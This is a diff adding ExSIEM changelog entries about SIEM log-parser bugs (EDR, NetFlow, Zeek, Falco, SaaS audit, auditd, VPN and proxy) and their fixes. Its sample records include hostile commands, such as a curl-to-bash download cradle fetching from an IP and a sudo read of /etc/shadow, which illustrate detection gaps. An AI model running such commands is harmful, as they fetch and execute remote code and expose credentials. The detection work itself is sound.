@@ -3,6 +3,192 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.762.0] - 2026-08-03
+
+### EDR lost the command line, the device and the prevention verdict
+
+**The command line was NULL in storage for the three biggest EDR sources.** It is the single highest-value EDR field, and Microsoft Defender for Endpoint, Carbon Black Cloud and Cortex XDR all name it with a **prefix** — `ProcessCommandLine`, `process_cmdline`, `actor_process_command_line`. `_kvMatch` anchors its key list with `(?:\b|")`, which cannot reach inside a prefixed name: there is no word boundary between the `s` of "Process" and the `C` of "CommandLine", and no quote there either. So:
+
+```
+MDE      → fields:{"fileName":"powershell.exe"}          ← no commandLine, no processName, no parentProcess
+CarbonBlack → fields:{"processName":"powershell.exe"}    ← no commandLine
+Cortex   → fields:{"mitreTechniqueId":"T1059.001"}       ← no commandLine
+```
+
+`logNormalizer` maps `fields.commandLine` onto the `CommandLine` alias that populates `normalized_payload`, so every encoded-PowerShell, LOLBin and living-off-the-land rule matched **nothing** on those three sources — an `-EncodedCommand` payload was in the record and in no field an analyst or a rule reads. Each vendor spelling is now listed in full, for the process, parent-process and command-line lists alike, with the **acting** process's command line taking precedence and the initiating parent only as a fallback — a rule that matches the parent when it meant the child is worse than no match at all.
+
+**The MDE /api/alerts payload lost its device.** `parseMSDefenderXDRJson`'s own gate is written for that payload's `da637…` id, but it read only `deviceName`, and that shape names the machine `computerDnsName`. A High-severity credential-dumping (T1003.001) alert therefore landed with **no device attribution**: no host to isolate, no join to that machine's other telemetry, no per-asset risk contribution. `evidence[]` hashes were dropped too — the post-parse IOC sweep only scans `message`, and the sha256 is not in the message — so threat-intel enrichment and hash pivots missed the tool that ran, and `status` never reached `action`.
+
+**CrowdStrike's prevention verdict never reached the event.** `DetectionSummaryEvent` was claimed by the generic `parseEDRJson`, ~46,000 lines ahead of `parseCrowdStrikeFalconJson` in source order, and emitted with no `action` at all — so nothing distinguished `"Prevention, process killed."` from a detect-only alert on an unmitigated host, and every triage rule and SOAR playbook branching on blocked-vs-not was unable to fire. The generic branch now hands the event to the specialist, which also surfaces the disposition and the Tactic/Technique CrowdStrike had **already assigned** (the extractor could only find a literal `T####`, which the Streaming payload does not contain) — kept in the right field, since `Technique` is sometimes the ATT&CK ID and sometimes its name, and a name filed where a rule expects `T1003` is its own defect.
+
+**BeyondTrust's denials were invisible.** The parser tests `/deny|block|rejected|failed/` against the status, and BeyondTrust writes `"Denied"` — `/deny/` does not match `"denied"`, deny vs deni. So the one event class an EPM integration is deployed to surface, a policy-blocked privileged launch (here `mimikatz.exe` blocked by a policy), was indexed at level `info` with no `action` field: below every severity threshold and matching no rule filtering on `action=deny/block`. Also removed the literal `"unknown"` principal a record with no user was given — not `undefined`, and never passed through `safeUser` — which collapsed all such events onto one synthetic entity in UEBA and entity search.
+
+**Verified:** `tsc --noEmit` clean · security-regression gate **1,767 passed / 0 failed** (on the merged tree, including main's newer invariants) · parser-universe 27/27 with the ratchet holding at 2,378 · parser-corpus 2,767/0 · parser-completeness 195/195 · health, affinity, microsoft-parsers, redos, count-consistency green. New behavioural block **2v** pairs a denial against an elevation and the acting process against its parent, and asserts the device, the IOC and the verdict each survive; source invariant **#682** pins the key lists, the hand-off and the denial pattern. 51 of the 58 findings in `docs/PARSER_AUDIT_FINDINGS.md` are now struck through.
+
+## [2.761.0] - 2026-08-02
+
+### Verified — the reported-broken user flows, exercised interactively in a real browser
+
+2.755.0 proved every page *loads* clean; this release proves the *interactions* work. New **`tools/ui-flow-tests.mjs`** drives real user flows in headless Chromium against the running product — clicking buttons, filling dialogs, submitting mutations — and asserts outcomes. **12/12 pass, zero uncaught JS errors**, and the tool creates its own fixtures and deletes them afterwards.
+
+The flows are exactly the ones from the original bug reports:
+
+- **Suppression-rule builder** (reported: "no fields populate here… also conditions too… we need more options for values"): the create dialog opens, the FIELD dropdown offers 11 suggestions, the OPERATOR dropdown offers all 15 operators, the VALUE suggestions **change contextually with the chosen field** (5 for `severity`), and a rule creates end-to-end and appears in the table.
+- **Offense search by ID** (requested feature): typing a `#`-prefixed id fragment into the search box finds the offense via the server-side filter.
+- **Case creation**: dialog → fill → submit → row exists via API → cleaned up.
+- **Agents** page renders its paginated fleet view.
+
+`playwright-core` is now a pinned devDependency so the browser tools (`ui-browser-sweep.mjs`, `ui-flow-tests.mjs`) are reproducible from a clean checkout.
+
+**Verified:** flow tests **12/12** · `tsc` clean · gate green.
+
+## [2.760.0] - 2026-08-03
+
+### Flow records lost the 5-tuple; NDR alerts lost their identity
+
+Four defects across the flow and network-detection families — plus six test suites that had never run.
+
+**nfdump's default export never reached the parser written for it.** nfdump's `-o line` output puts Proto *third* — before the `Src:Port -> Dst:Port` pair — but the dispatch gate demanded the protocol token to the **right** of the arrow. Branch 1 of `parseNetFlow`, written for exactly that format, was therefore dead code, and every NetFlow v5/v9/IPFIX text export fell through the entire chain to the raw fallback:
+
+```
+{"parserUsed":"raw","category":"raw","sourceIp":"10.4.2.15"}   ← no dst IP, no port, no protocol, no bytes
+```
+
+`sourceIp` came only from the generic first-IP sweep, so not even the *direction* was guaranteed. Any rule keying on destinationIp/port/protocol over flow data — egress to a rare port, SMB lateral movement, C2 destination pivots — saw nothing. The gate now requires the three tokens rather than their order; the alternate proto-after-arrow layout is unchanged.
+
+**`parseNetflowB169Json` claimed on a nested key it never read.** The gate accepted any JSON carrying a nested `netflow` object, but the emission block read only *flat* top-level keys. Nested `netflow.*` is precisely what the Logstash netflow codec and the Elastic Filebeat netflow module produce — one of the most common NetFlow JSON delivery paths — so every such flow landed as an empty-message, IP-less, port-less, protocol-less row. That is **strictly worse than not claiming it**: the generic JSON fallback would at least have left the payload in `message` where a regex rule could hit it. Beaconing, egress-volume and lateral-SMB rules were blind on this source. It now reads `ipv4_src_addr`/`ipv4_dst_addr`, `l4_src_port`/`l4_dst_port`, `protocol`, `in_pkts` and `in_bytes`.
+
+**Every Zeek notice normalized to the same string.** `notice.log` is the alert-bearing Zeek/Corelight log type — Intel::Notice, Scan::Port_Scan, SSL::Invalid_Server_Cert, TeamCymruMalwareHashRegistry::Match — and the message template referenced neither `note` (the notice **name**) nor `msg` (the description, which carries the indicator that actually hit). Worse, the action chain put `actions[0]` ahead of `note`, and Zeek sets the constant `Notice::ACTION_LOG` on essentially every notice, so `note` was unreachable in practice: a port scan and an invalid server cert produced the same message text *and* the same action value, so no rule, dedup key or triage query could tell them apart. Two further gaps in the same parser: `notice.log` flattens its endpoints to `src`/`dst` rather than the `id.orig_h`/`id.resp_h` tuple, so the alert records had **no source and no destination at all**; and the gate required Corelight's sensor-added `_system_name`, excluding open-source Zeek's own JSON `notice.log` from its parser entirely.
+
+**Every Darktrace model breach read "anomaly".** The parser took the model from `threat.name`, but the `/modelbreaches` API carries it at `model.then.name` / `model.now.name`, so the fallback literal was emitted every time — collapsing "Compromise / Beaconing to Rare Endpoint" and "Device / Anomalous SMB Session" into byte-identical messages. The model name **is** Darktrace's detection identity, what an analyst triages on and what every correlation or suppression rule keys on, so the product contributed a score and a device and nothing else. The breach destination was never emitted either.
+
+**Six test suites had never run.** Each called `require("crypto")` at module scope, which is not defined in an ES module, so each threw at import. Replaced with a `node:crypto` import. `supply-chain-typosquat-install-flags`, the one of the six with no database dependency, now runs **21/21**; the other five get past import and fail only on the absent database.
+
+**Verified:** `tsc --noEmit` clean · security-regression gate **1,748 passed / 0 failed** · parser-universe 26/26 with the ratchet holding at 2,378 · parser-corpus 2,767/0 · parser-completeness 195/195 · health, affinity, microsoft-parsers, redos, count-consistency green. New behavioural block **2u** asserts the 5-tuple and the detection identity, paired against the reverse checks that the alternate nfdump order still parses and that a Zeek `conn` record keeps `conn_state` as its action; source invariant **#681** pins the gate and the field reads. 47 of the 58 findings in `docs/PARSER_AUDIT_FINDINGS.md` are now struck through.
+
+## [2.759.0] - 2026-08-03
+
+### Falco alerts named neither the workload nor the far end of the connection
+
+Three defects in the container runtime detection source.
+
+**The k8saudit plugin's actor was never read.** Falco's k8saudit ruleset — Create Privileged Pod, Attach/Exec Pod, Create HostNetwork Pod, K8s Secret Get Successfully, ClusterRole With Wildcard Created — is the primary Kubernetes runtime detection source, and it names its principal under `ka.user.name` with the scope under `ka.target.namespace` / `ka.target.name`. The parser read neither:
+
+```
+{"source":"falco","level":"error","message":"[Create Privileged Pod] Critical Pod started with privileged container"}
+```
+
+No `user`, no namespace, no pod. Every one of those alerts stored as "a privileged pod was created somewhere by someone" — nothing to pivot to an identity, nothing to join against the audit trail, no namespace to scope a rule to.
+
+**`hostname` was set to the container name.** Asset correlation and UEBA therefore bound each alert to a host that does not exist, so per-node baselining and every host-based join were wrong — a namespace-escape alert on `ip-10-42-7-19.ec2.internal` was filed against a "host" called `payments`. The node is `k8s.node.name`, or the envelope hostname the Falco agent stamps; the container name is now kept as a field of its own. `container.id`, `k8s.ns.name`, `k8s.pod.name` and `proc.cmdline` — the identifiers needed to answer *which workload* and to contain it, plus the field a shell/escape rule keys on — were absent from every alert, present only by accident of JSON key ordering inside the truncated `rawLine`.
+
+**`fd.rip`, the remote endpoint, was written into `sourceIp`.** An outbound connection therefore reported the **C2 address as the source of the event**: a hunt for "who talked to this IP" found nothing, and the container's own address was never recorded at all. `destinationIp` — which threat-intel enrichment and egress-blocklist correlation key on — was never populated, so no IOC match and no egress rule could fire on a Falco alert, even though Falco's unexpected-outbound-connection rules are the container network-detection workhorse. On a `connect` event the local address is now the source and the remote address the destination, with the remote port and protocol alongside.
+
+**Verified:** `tsc --noEmit` clean · security-regression gate **1,738 passed / 0 failed** · parser-universe 25/25 with the ratchet holding at 2,378 · parser-corpus 2,767/0 · parser-completeness 195/195 · health, affinity, microsoft-parsers, redos, count-consistency green. New behavioural block **2t** asserts the actor, the node-vs-container distinction and the connection direction — including that the container's own address is still recorded as the source; source invariant **#680** pins the field reads. 43 of the 58 findings in `docs/PARSER_AUDIT_FINDINGS.md` are now struck through.
+
+## [2.758.0] - 2026-08-03
+
+### SaaS collaboration events named the actor but never the object
+
+On a collaboration platform the **object is the finding** — which file was shared, which repo was made public, who it went to — and four parsers dropped it.
+
+**GitLab never read the change/from/to triple.** "Repository visibility changed to Public" and "member promoted to Owner" both collapsed to the same two constant strings:
+
+```
+access_level Developer→Owner  →  {"action":"User change",    "msg":"User change Project=77 by Mallory Admin"}
+visibility Private→Public     →  {"action":"Project change", "msg":"Project change Project=42 by Mallory Admin"}
+```
+
+Indistinguishable from an archive, a rename or a description edit, so the two highest-value GitLab detections were unwritable. The event also emitted a bare numeric where a name belongs — `Project=77` is actually *user bob* — which breaks entity pivoting and enrichment. The triple is now read and surfaced (`change=access_level Developer->Owner`), `target_details`/`entity_path` name the object, and a repo made Public or a promotion to Owner/Maintainer is no longer level `info`.
+
+**GitLab's audit_events REST API records failed every parser.** That shape nests everything under `details`, and the gate read only the top level — so any deployment pulling audit events over REST, which is the **only** route on gitlab.com SaaS where `audit_json.log` does not exist, got zero normalized fields: no user, no action, no repo, no level, and the entire raw blob as the message. Only `sourceIp` survived, via generic IP scraping, and every GitLab audit rule silently matched nothing. Both shapes are now accepted.
+
+**Box read `source.name`, but Box puts a file's name in `source.item_name`.** Only a *user* source object has `.name` — which is exactly why the `FAILED_LOGIN` control worked and hid the defect. Every SHARE / DOWNLOAD / UPLOAD / DELETE arrived with an empty slot where the file belongs:
+
+```
+SHARE    -> {"msg":"SHARE:  user=jane@contoso.com","action":"allow"}
+DOWNLOAD -> {"msg":"DOWNLOAD:  user=jane@contoso.com","action":"allow"}
+```
+
+You could see that jane@contoso.com shared *something* and never *what*. And the action was overwritten with allow/deny — unlike the Slack and Dropbox parsers, which preserve the event type — so no rule could key on the share itself either: an open public link to `Q3-Forecast-FINAL.xlsx` was field-for-field identical to a routine preview. The item name, its parent folder and the shared-link access level are now emitted, the event type survives as the action, and an `open` link is `warn`.
+
+**SharePoint/OneDrive file audit was claimed by `parseOffice365`**, which sits ~44,000 lines earlier in source order, leaving `parseSharePointAudit` structurally unreachable. An `AnonymousLinkCreated` kept only the actor and the operation name — the file that was exposed (`ObjectId`/`SourceFileName`), the site, and the external recipient (`TargetUserOrGroupName`, with `TargetUserOrGroupType=Guest` saying they are outside the tenant) were all discarded — and it was emitted at level `info` in category `authentication`, because SharePoint falls in that parser's authentication branch, so the clearest exfiltration signal a tenant produces did not surface as a data-access alert at all. `parseOffice365` now hands those records to the specialist, which emits the file, the site and the recipient, and stamps an anonymous or cross-tenant share as `error`.
+
+Also rewrote the auditd hex-decode guard's length check arithmetically: `(?:[0-9A-Fa-f]{2}){2,}` is the nested-quantifier shape the ReDoS scanner flags, and it runs on every auditd field on the ingest hot path.
+
+**Verified:** `tsc --noEmit` clean · security-regression gate **1,731 passed / 0 failed** · parser-universe 24/24 with the ratchet holding at 2,378 · parser-corpus 2,767/0 · parser-completeness 195/195 · parser-corpus-redos 16/0 · health, affinity, microsoft-parsers, count-consistency green. New behavioural block **2s** asserts each object survives and pairs it against the reverse checks that a Box `FAILED_LOGIN` is still `warn` and a non-SharePoint unified-audit record still routes to `office365`; source invariant **#679** pins the field reads and the hand-off. 40 of the 58 findings in `docs/PARSER_AUDIT_FINDINGS.md` are now struck through.
+
+## [2.757.0] - 2026-08-03
+
+### Linux host telemetry broke the moment the host forwarded it
+
+Four defects that all worked when the file was read **locally** and failed **over syslog** — which is the normal enterprise deployment, so the gap was invisible to spot checks.
+
+**Sudo over syslog lost the invoking user AND the privileged command.** `parseSyslog3164` already hands auth daemons to `parseAuthLog` and returns a finished `syslog3164_auth` record. The dispatcher then threw it away: it re-parsed the inner message and preferred *any* result whose `parserUsed` was not `raw`/`syslog3164`. A sudo body is nothing but `k=v` pairs, so `kv-generic` always won:
+
+```
+local  {"p":"authlog","cat":"authentication","user":"alice","action":"sudo: /usr/bin/cat /etc/shadow"}
+<85>…  {"p":"kv-generic","cat":"general"}                       ← same event, forwarded
+```
+
+Every forwarded privilege escalation arrived as category `general` with `user` and `action` NULL, so `action~"sudo:"` rules and every privilege-escalation dashboard saw **zero** events from forwarded hosts while working perfectly on locally-read files. sshd survived — its message contains no `k=v` — which is exactly what hid the defect. Only a *generic* envelope may now be overridden by the inner re-parse.
+
+**RFC5424-forwarded auth was never normalized at all.** `parseSyslog5424` had no `AUTH_PROGRAM_RE` hand-off, and the dispatcher's inner re-parse cannot rescue it: the bare body `Failed password for root from 203.0.113.77 port 51515 ssh2` carries no syslog framing for `parseAuthLog`'s regex to anchor on, so it returns `raw` and the branch rejects it. RFC5424 is what rsyslog emits under `RSYSLOG_SyslogProtocol23Format` and what syslog-ng's `syslog()` driver emits — the standard for TLS/relay forwarding. On those hosts a **failed root login was field-identical to a successful publickey login**: same category `syslog`, same level `info`, `user` and `action` both NULL. Brute-force threshold rules, impossible-travel and first-time-root-login detections all saw nothing. The hand-off now mirrors the 3164 one, and the 5424 envelope timestamp stays authoritative — the reconstructed year-less stamp exists only to satisfy `parseAuthLog`'s regex and is never stored as the event time.
+
+**auditd EXECVE argv was parsed into a local map and emitted nowhere.** EXECVE is the record that carries the argv, and the executed command line is the single highest-value field in Linux process telemetry. Worse, the post-parse extractor's user-agent fallback matches any trailing quoted token containing `curl`/`wget`/`python`, so a download cradle landed in `fields.userAgent`:
+
+```
+{"p":"auditd","cat":"process","fields":{"userAgent":"curl -s http://198.51.100.9/x.sh | bash"}}
+```
+
+Doubly harmful — command-line rules (`fields.commandLine contains "| bash"`, LOLBin and download-cradle detections) found nothing, and the UA baselines UEBA builds were poisoned with shell commands. And an EXECVE whose last argument didn't happen to look like a user agent lost the argv entirely. argv is now reconstructed in index order with auditd's **hex encoding decoded** — auditd hex-encodes any argument containing a space or quote, which is precisely the shape an attacker's command line has — with PROCTITLE decoded as a fallback. Populating `fields` on the record also stops the extractor from running on the line at all, which is what caused the misfiling.
+
+**`parseAuditd` stole every SELinux AVC line.** Dispatch is source-ordered: `parseAuditd` is step 10 with the gate `/^type=\w+\s+msg=audit/`, and native `/var/log/audit/audit.log` AVC records start `type=AVC msg=audit(` — so `parseSELinuxAVC` at step 230 was **structurally unreachable for its primary source**. An AVC record has no `op=` and `isExec` is false, so `action` came out `undefined` and `action=deny` rules never matched an SELinux denial; a *granted* AVC was stamped `warn` identically to a denial; and `comm=` plus the `scontext`/`tcontext` pair — the two fields every AVC rule keys on — were dropped. The `node=`-prefixed variant (remote audispd forwarding) escaped the gate and reached the right parser, so the same event normalized two incompatible ways depending only on transport. `parseAuditd` now declines AVC verdict lines, and `parseSELinuxAVC` emits the security contexts, the object class, the target name, and whether the policy was actually **enforcing** (`permissive=1` means the denial was logged but allowed — the opposite operational meaning).
+
+**Verified:** `tsc --noEmit` clean · security-regression gate **1,722 passed / 0 failed** · parser-universe 22/22 with the ratchet holding at 2,378 · parser-corpus 2,767/0 · parser-completeness 195/195 · parser-health, parser-affinity, microsoft-parsers, count-consistency all green. New behavioural block **2r** pairs each forwarded form against its locally-read equivalent and guards that a `SYSCALL` record still routes to `auditd`; source invariant **#678** pins the dispatch gates and both hand-offs. 36 of the 58 findings in `docs/PARSER_AUDIT_FINDINGS.md` are now struck through.
+
+## [2.756.0] - 2026-08-03
+
+### Remote access and web proxy: the failed login and the blocked request both arrived unattributed
+
+Two parser families, ten defects, each reproduced against a realistic vendor record before it was touched.
+
+**VPN / network gear — six shapes, each losing the one field an investigation starts from.**
+
+*OpenVPN never reached a parser at all.* The dispatch gate accepted `openvpn`/`ovpn-`, `TLS: Initial packet from`, `MULTI:`, `VERIFY OK|ERROR … CN=` and `AUTH_FAILED`. None of those appear on the lines `openvpn-server` actually writes when a password is wrong:
+
+```
+Sun Aug  3 10:15:22 2026 us=123456 203.0.113.9:51515 AUTH-PAM: BACKGROUND: user 'jdoe' failed to authenticate: Authentication failure
+Sun Aug  3 10:15:30 2026 203.0.113.9:51515 TLS Auth Error: Auth Username/Password verification failed for peer
+```
+
+Both fell through to the raw fallback — `category="raw"`, `action=undefined`, no user — so any rule keyed on `category=vpn` or `action=auth_failed` counted **zero**, and per-source failure thresholds never fired. `parseOpenVPN`'s own `isFailed` regex already contained `TLS (?:Auth )?Error`: dead code it could never see, because the gate in front of it excluded the line. Both gates now accept the real shapes, and the quoted rejected account (`user 'jdoe'`) is extracted, so a VPN password spray can be counted per target account.
+
+*A Pulse Connect Secure brute force was recorded as a SQL Server event.* `parseMSSQLAudit`'s gate was the bare words `Login failed` — which is not SQL Server wording. Pulse/Ivanti writes `Login failed using auth server LDAP-Auth (LDAP Server)`, and MSSQL sits earlier in source order, so it claimed the line. Since dispatch is a linear chain in source order, the specific parser downstream was unreachable. The gate now requires SQL Server's own phrasing, `Login failed for user '<name>'`, and the reverse direction is pinned by a test so a genuine `Login failed for user 'sa'` still routes to `mssql`. Pulse's native `ive` syslog format is additionally **positional, not key=value** —
+
+```
+… - ive - [203.0.113.9] jdoe(Users)[Employees] - Login failed using auth server LDAP-Auth
+```
+
+— so reading only `kv.primaryUsername || kv.user` yielded `undefined` on every native-format line, including every authentication failure, on the single most-exploited VPN appliance family in the field. The positional form is now read too.
+
+*Cisco named nobody on four different shapes.* The user chain covered `User <x>`, `[user: x]`, `user = x` and `by x on console|vty|tty`, and nothing else:
+
+| Shape | Line | Was |
+|---|---|---|
+| ASA 611102 | `User authentication failed: IP address: …, Uname: jdoe` | no user, category `network`, **level `info`** |
+| ASA 113019 | `Group = VPN-Users, Username = jdoe, … Session disconnected … Bytes xmt/rcv` | no user, category `network` |
+| NX-OS | `Configured from vty by netadmin on 10.0.0.99@pts/0` | no user |
+| IOS AAA | `Attempting AAA authentication for user jdoe from … failed` | no user |
+
+Note `\buser\s*=\s*` cannot match inside the word `Username`, and the IOS-only `on (console|vty|tty)` anchor cannot match NX-OS's `on <ip>@pts/N`. 611102 is ASA's generic device- and WebVPN-auth failure, so failed-login-by-user counting on ASA was silently lossy; 113019 is the VPN teardown record carrying `Bytes xmt`/`Bytes rcv`, so VPN data-exfil-volume rules lost the user they must pivot on; NX-OS's is the record of **who changed a datacenter switch's configuration**. Both ASA messages are numeric, carrying no AUTH mnemonic, so they were also filed under generic `network` — they are now `authentication` and `vpn` respectively. And because Cisco stamps 611102 at **severity 6**, the severity→level mapping filed a rejected credential at `info`, below every alerting and dashboard threshold; a failed or blocked authentication is now at least `warn` whatever severity the device chose.
+
+*FortiGate's entire SSL-VPN estate was filed as routine system noise.* `FORTINET_CATEGORIES` had no `vpn` key, so `CATEGORIES[subtype] || CATEGORIES[type]` fell back to `type="event"` → `system` for every tunnel-up, tunnel-down and `ssl-login-fail` record — including a brute force against `administrator` at `level=alert`. Any rule, dashboard or UEBA feature scoped to `category in (vpn, authentication)` silently excluded the whole fleet. Added `vpn`, `user`, `wireless`, `ha`, `router`, `sdwan`, `wad` and `security-rating`.
+
+**Web proxy — four defects.** Blue Coat ProxySG's default layout is **positional ELFF**, which splits the URL across `cs-uri-scheme` / `cs-host` / `cs-uri-path` / `cs-uri-query`, so a regex hunting for `https?://…` can never match one: the HTTP status, the method, the path and the **entire query string** — where SQLi, XSS and traversal actually appear — were all dropped, and the verdict came from a keyword scan that matched `OBSERVED`, a *monitoring* disposition rather than an allow, so a `403 TCP_DENIED` was byte-identical to a `200`. The columns are now read positionally and the verdict comes from `sc-filter-result`/status. Envoy/Istio access JSON carries no vendor tag, so it fell to the generic parser and was emitted with **no source IP at all** — the shape is now recognised structurally (`downstream_remote_address` plus `response_code`/`upstream_host`, or `response_flags` plus `authority`), and behind a load balancer the true client is taken from the first `x-forwarded-for` entry. Cloudflare read `ClientRequestPath`, discarding the query string that is usually the reason the WAF fired; it now prefers `ClientRequestURI`. Apache CLF refused a `-` response-size field, which is legal on HEAD, 304, 204 and aborted requests, dropping those lines entirely.
+
+**Verified:** `tsc --noEmit` clean · security-regression gate **1,713 passed / 0 failed** · parser-universe **22/22** with the coverage ratchet holding at floor 2,378 · parser-completeness 195/195 · parser-corpus, parser-health, parser-affinity, microsoft-parsers and both ReDoS suites green. New behavioural blocks **2p** (web proxy) and **2q** (VPN/network) in `tests/parser-universe.test.ts`; source invariants **#675** and **#677** in `tests/security-regression.test.ts`. 32 of the 58 findings in `docs/PARSER_AUDIT_FINDINGS.md` are now struck through.
+
 ## [2.755.0] - 2026-08-02
 
 ### Verified — every page of the app, in a real browser
